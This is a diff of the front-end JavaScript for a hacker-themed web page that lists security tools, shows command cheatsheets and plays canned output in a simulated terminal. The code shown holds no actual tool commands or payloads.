+        container.innerHTML = '<div style="padding: 20px; text-align: center; color: var(--text-dim); font-size: 12px;">NO BLACKSITE MODULES MATCH SEARCH</div>';
+        return;
+      }
+
+      filtered.forEach(tool => {
+        const card = document.createElement('div');
+        card.className = `lab-card ${tool.id === currentTool.id ? 'active' : ''}`;
+        card.onclick = () => {
+          playBeep(900, 0.04);
+          selectTool(tool.id);
+          // If on mobile, auto-switch to war room view
+          if (window.innerWidth <= 992) {
+            switchView('chamber');
+          }
         };
-        let activeModule = 'ai_core';
-        let activeCategory = 'all';
-        let isRunning = false;
-        function switchMobileTab(view) {
-            const layout = document.getElementById('mainLayout');
-            const tabMods = document.getElementById('mobTabModules');
-            const tabCons = document.getElementById('mobTabConsole');
-            if (!layout || !tabMods || !tabCons) return;
-            playSfx('click');
-            if (view === 'modules') {
-                layout.classList.remove('mobile-view-console');
-                layout.classList.add('mobile-view-modules');
-                tabMods.classList.add('active');
-                tabCons.classList.remove('active');
-            } else {
-                layout.classList.remove('mobile-view-modules');
-                layout.classList.add('mobile-view-console');
-                tabCons.classList.add('active');
-                tabMods.classList.remove('active');
-            }
+
+        card.innerHTML = `
+          <div class="card-top">
+            <span class="card-badge">${tool.badge}</span>
+            <span class="card-category">${tool.category}</span>
+          </div>
+          <div class="card-title">${tool.name}</div>
+          <div class="card-desc">${tool.desc}</div>
+        `;
+        container.appendChild(card);
+      });
+    }
+
+    // Select Active Tool & Populate Right Chamber
+    function selectTool(toolId) {
+      const tool = TOOLS_DB.find(t => t.id === toolId);
+      if (!tool) return;
+      currentTool = tool;
+
+      // Update card highlighting
+      document.querySelectorAll('.lab-card').forEach(card => card.classList.remove('active'));
+      renderToolList();
+
+      // Update Chamber Info
+      document.getElementById('activeToolName').innerHTML = `<span class="accent">//</span> ${tool.name}`;
+      document.getElementById('activeToolMeta').innerText = `CATEGORY: ${tool.category} // ${tool.badge} // STATUS: ACTIVE IN MEMORY`;
+      document.getElementById('activeTerminalTag').innerText = `${tool.name} // CLI SIMULATOR`;
+      document.getElementById('cliCommandInput').value = tool.defaultCmd;
+
+      // Render Dynamic Command Grid Cheatsheet
+      renderCommands(tool);
+
+      // Reset Terminal with default startup
+      clearTerminal();
+      printTermLine(`[DX08] Activated Blacksite Module: ${tool.name}`, 'term-success');
+      printTermLine(`[INFO] Type commands or click "RUN IN SANDBOX" below.`, 'term-dim');
+      printTermLine(`dx08@blacksite:~# ${tool.defaultCmd}`, 'term-cmd');
+    }
+
+    // Render Commands Cheatsheet for Selected Tool
+    function renderCommands(tool) {
+      const grid = document.getElementById('commandGrid');
+      grid.innerHTML = '';
+
+      tool.commands.forEach((c) => {
+        const box = document.createElement('div');
+        box.className = 'command-box';
+        box.innerHTML = `
+          <div class="cmd-header">
+            <span class="cmd-label">${c.title}</span>
+            <div class="cmd-actions">
+              <button class="btn-action-sm" onclick="runSpecificCommand('${escapeQuotes(c.syntax)}')">RUN &gt;&gt;</button>
+              <button class="btn-action-sm" onclick="copyToClipboard('${escapeQuotes(c.syntax)}')">COPY</button>
+            </div>
+          </div>
+          <div class="cmd-syntax-wrapper">${escapeHtml(c.syntax)}</div>
+          <div class="cmd-explanation">${c.desc}</div>
+        `;
+        grid.appendChild(box);
+      });
+    }
+
+    function escapeQuotes(str) {
+      return str.replace(/'/g, "\\'").replace(/"/g, '&quot;');
+    }
+
+    function escapeHtml(str) {
+      return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+    }
+
+    // Filter tools based on Category
+    function setCategory(cat, el) {
+      playBeep(1100, 0.03);
+      activeCategory = cat;
+      document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+      el.classList.add('active');
+      renderToolList();
+    }
+
+    function filterTools() {
+      renderToolList();
+    }
+
+    // Execute Active Lab
+    function executeCurrentLab() {
+      playBeep(650, 0.1);
+      const cmd = document.getElementById('cliCommandInput').value || currentTool.defaultCmd;
+      runSpecificCommand(cmd);
+    }
+
+    // Run Command Simulation in Terminal
+    function runSpecificCommand(cmd) {
+      playBeep(850, 0.08);
+      document.getElementById('cliCommandInput').value = cmd;
+      printTermLine(`dx08@blacksite:~# ${cmd}`, 'term-cmd');
+
+      printTermLine(`[EXECUTING] Initializing runtime hooks and process isolation...`, 'term-dim');
+      
+      let delay = 350;
+      currentTool.simOutput.forEach((line) => {
+        setTimeout(() => {
+          let style = '';
+          if (line.includes('open') || line.includes('Cracked') || line.includes('SUCCESS') || line.includes('vulnerable')) {
+            style = 'term-success';
+          } else if (line.includes('WARNING') || line.includes('[!]')) {
+            style = 'term-warn';
+          } else if (line.includes('ERROR') || line.includes('Denied')) {
+            style = 'term-err';
+          }
+          printTermLine(line, style);
+        }, delay);
+        delay += 180;
+      });
+
+      setTimeout(() => {
+        printTermLine(`[OPERATION COMPLETED] Process returned 0 (SUCCESS)`, 'term-success');
+      }, delay + 100);
+    }
+
+    function printTermLine(text, styleClass = '') {
+      const term = document.getElementById('terminalOutput');
+      const div = document.createElement('div');
+      div.className = `term-line ${styleClass}`;
+      div.innerText = text;
+      term.appendChild(div);
+      term.scrollTop = term.scrollHeight;
+    }
+
+    function clearTerminal() {
+      playBeep(450, 0.05);
+      document.getElementById('terminalOutput').innerHTML = '';
+    }
+
+    function handleInputKey(e) {
+      if (e.key === 'Enter') {
+        const cmd = e.target.value.trim();
+        if (cmd) {
+          runSpecificCommand(cmd);
         }
-        function renderModulesList() {
-            const container = document.getElementById('modulesList');
-            if (!container) return;
-            const query = (document.getElementById('searchInput')?.value || '').toLowerCase();
-            const keys = Object.keys(DB);
-            let html = '';
-            keys.forEach(key => {
-                const item = DB[key];
-                const matchCat = (activeCategory === 'all' || item.category === activeCategory);
-                const matchQuery = (item.name.toLowerCase().includes(query) || item.desc.toLowerCase().includes(query) || key.toLowerCase().includes(query));
-                if (matchCat && matchQuery) {
-                    const isActive = (key === activeModule) ? 'active' : '';
-                    html += `
-                        <div class="module-item ${isActive}" onclick="loadModule('${key}')">
-                            <div class="card-badge">${item.badge}</div>
-                            <div class="card-title">${item.name}</div>
-                            <p class="card-desc">${item.desc}</p>
-                            <div class="card-footer-env">
-                                <span class="dot"></span>
-                                <span>${item.envTag}</span>
-                            </div>
-                        </div>
-                    `;
-                }
-            });
-            container.innerHTML = html || '<div style="padding: 20px; color: var(--text-dim); text-align: center;">No environments match filter.</div>';
-        }
-        function loadModule(key) {
-            if (!DB[key]) return;
-            activeModule = key;
-            playSfx('click');
-            const item = DB[key];
-            document.getElementById('heroTitle').textContent = item.name;
-            document.getElementById('heroDesc').textContent = item.desc;
-            document.getElementById('heroEngine').textContent = item.engine;
-            document.getElementById('heroStatus').textContent = item.status;
-            document.getElementById('commandPreview').textContent = item.command;
-            appendLog(`Mounted research environment: [${item.name}]`, 'info');
-            renderModulesList();
-            if (window.innerWidth <= 992) {
-                switchMobileTab('console');
-            }
-        }
-        function filterModules() {
-            renderModulesList();
-        }
-        function setCategory(cat, btn) {
-            activeCategory = cat;
-            playSfx('click');
-            document.querySelectorAll('.chip').forEach(c => c.classList.remove('active'));
-            btn.classList.add('active');
-            renderModulesList();
-        }
-        function appendLog(text, type = 'info') {
-            const body = document.getElementById('terminalBody');
-            if (!body) return;
-            const time = new Date().toTimeString().split(' ')[0];
-            const div = document.createElement('div');
-            div.className = 'log-line';
-            div.innerHTML = `
-                <span class="log-time">[${time}]</span>
-                <span class="log-text log-${type}">${text}</span>
-            `;
-            body.appendChild(div);
-            body.scrollTop = body.scrollHeight;
-        }
-        function clearTerminal() {
-            playSfx('click');
-            const body = document.getElementById('terminalBody');
-            if (body) {
-                body.innerHTML = `
-                    <div class="log-line">
-                        <span class="log-time">[READY]</span>
-                        <span class="log-text log-success">Terminal buffer flushed. Ready for commands.</span>
-                    </div>
-                `;
-            }
-        }
-        function copyCommand() {
-            playSfx('click');
-            const cmd = document.getElementById('commandPreview')?.textContent;
-            if (cmd) {
-                navigator.clipboard.writeText(cmd).then(() => {
-                    const tag = document.getElementById('syntaxTag');
-                    if (tag) {
-                        tag.textContent = 'COPIED!';
-                        tag.style.color = 'var(--cyan)';
-                        setTimeout(() => {
-                            tag.textContent = 'STANDBY';
-                            tag.style.color = 'var(--text-muted)';
-                        }, 2000);
-                    }
-                    appendLog(`Copied syntax: ${cmd}`, 'success');
-                });
-            }
-        }
-        function runExecution() {
-            if (isRunning) return;
-            isRunning = true;
-            playSfx('exec');
-            const item = DB[activeModule];
-            const btn = document.getElementById('runBtn');
-            const status = document.getElementById('terminalStatus');
-            if (btn) {
-                btn.disabled = true;
-                btn.textContent = 'RUNNING AUDIT...';
-            }
-            if (status) {
-                status.textContent = 'PROCESSING...';
-                status.style.color = 'var(--warning)';
-            }
-            appendLog(`ENTER THE LAB: ${item.command}`, 'warning');
-            let index = 0;
-            const interval = setInterval(() => {
-                if (index < item.logs.length) {
-                    const log = item.logs[index];
-                    appendLog(log.text, log.type);
-                    playSfx('stream');
-                    index++;
-                } else {
-                    clearInterval(interval);
-                    isRunning = false;
-                    if (btn) {
-                        btn.disabled = false;
-                        btn.textContent = 'ENTER THE LAB';
-                    }
-                    if (status) {
-                        status.textContent = 'ONLINE // READY';
-                        status.style.color = 'var(--cyan)';
-                    }
-                    appendLog(`Environment task completed (EXIT 0).`, 'success');
-                }
-            }, 420);
-        }
-        function handleCliInput(e) {
-            if (e.key === 'Enter') {
-                const input = document.getElementById('cliInput');
-                if (!input) return;
-                const raw = input.value.trim();
-                if (!raw) return;
-                appendLog(`dx08@root:~# ${raw}`, 'info');
-                playSfx('click');
-                input.value = '';
-                const parts = raw.split(' ');
-                const cmd = parts[0].toLowerCase();
-                switch(cmd) {
-                    case 'help':
-                        appendLog('COMMANDS: help | tools | mount <tool_key> | run | clear | ping | whoami', 'dim');
-                        break;
-                    case 'tools':
-                        appendLog('AVAILABLE KEYS: ' + Object.keys(DB).join(', '), 'dim');
-                        break;
-                    case 'mount':
-                        if (parts[1] && DB[parts[1]]) {
-                            loadModule(parts[1]);
-                        } else {
-                            appendLog('Usage: mount <lab_key>. Type "tools" to list.', 'danger');
-                        }
-                        break;
-                    case 'run':
-                        runExecution();
-                        break;
-                    case 'clear':
-                    case 'cls':
-                        clearTerminal();
-                        break;
-                    case 'whoami':
-                        appendLog('root (UID 0, GID 0, Capabilities: CAP_NET_RAW, CAP_SYS_ADMIN)', 'success');
-                        break;
-                    case 'ping':
-                        appendLog('PONG: Ingress node nominal (22ms).', 'success');
-                        break;
-                    default:
-                        appendLog(`Command not found: "${cmd}". Type "help" for syntax.`, 'warning');
-                        break;
-                }
-            }
-        }
-        setInterval(() => {
-            const el = document.getElementById('telemetryLatency');
-            if (el) {
-                const ms = 18 + Math.floor(Math.random() * 8);
-                el.textContent = `${ms}ms`;
-            }
-        }, 3000);
-        window.addEventListener('DOMContentLoaded', () => {
-            renderModulesList();
-            loadModule('ai_core');
-        });
-    </script>
+      }
+    }
+
+    // Copy to clipboard helper
+    function copyToClipboard(text) {
+      playBeep(1200, 0.04);
+      navigator.clipboard.writeText(text).then(() => {
+        printTermLine(`[CLIPBOARD] Command copied: ${text}`, 'term-warn');
+      }).catch(() => {
+        printTermLine(`[ERROR] Failed to access system clipboard`, 'term-err');
+      });
+    }
+
+    // Mobile Switcher Function
+    function switchView(view) {
+      playBeep(700, 0.05);
+      const container = document.getElementById('warRoomContainer');
+      const tabCatalog = document.getElementById('tabCatalog');
+      const tabChamber = document.getElementById('tabChamber');
+
+      if (view === 'chamber') {
+        container.classList.add('show-chamber');
+        tabChamber.classList.add('active');
+        tabCatalog.classList.remove('active');
+      } else {
+        container.classList.remove('show-chamber');
+        tabCatalog.classList.add('active');
+        tabChamber.classList.remove('active');
+      }
+    }
+  </script>
 </body>
 </html>
